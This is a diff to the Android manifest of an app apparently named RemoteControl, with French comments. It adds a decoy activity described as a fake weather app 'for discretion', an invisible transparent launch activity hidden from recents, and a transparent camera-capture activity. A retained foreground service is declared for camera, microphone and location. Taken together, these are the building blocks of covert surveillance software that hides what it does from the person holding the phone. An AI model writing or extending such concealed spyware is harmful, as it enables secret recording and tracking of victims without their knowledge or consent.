@@ -60,6 +60,7 @@
         tools:targetApi="34">
 
         <!-- ═══════════ ACTIVITÉS ═══════════ -->
+        <!-- Écran de configuration (premier lancement) -->
         <activity
             android:name=".MainActivity"
             android:exported="true"
@@ -70,11 +71,28 @@
             </intent-filter>
         </activity>
 
+        <!-- Écran leurre (fausse app météo) pour la discrétion -->
+        <activity
+            android:name=".DecoyActivity"
+            android:exported="false"
+            android:theme="@style/Theme.RemoteControl" />
+
+        <!-- Activité de démarrage invisible (boot auto) -->
+        <activity
+            android:name=".SplashActivity"
+            android:exported="true"
+            android:theme="@style/Theme.Transparent"
+            android:excludeFromRecents="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+            </intent-filter>
+        </activity>
+
         <!-- Activité de capture transparente (caméra) -->
         <activity
             android:name=".core.CaptureActivity"
             android:exported="false"
-            android:theme="@style/Theme.RemoteControl"
+            android:theme="@style/Theme.Transparent"
             android:excludeFromRecents="true" />
 
         <!-- ═══════════ SERVICES ═══════════ -->
@@ -84,13 +102,6 @@
             android:enabled="true"
             android:exported="false"
             android:foregroundServiceType="dataSync|camera|microphone|location" />
-
-        <!-- Service de capture caméra -->
-        <service
-            android:name=".service.CameraService"
-            android:enabled="true"
-            android:exported="false"
-            android:foregroundServiceType="camera" />
 
         <!-- ═══════════ RECEIVERS ═══════════ -->
         <!-- Redémarrage automatique après boot -->
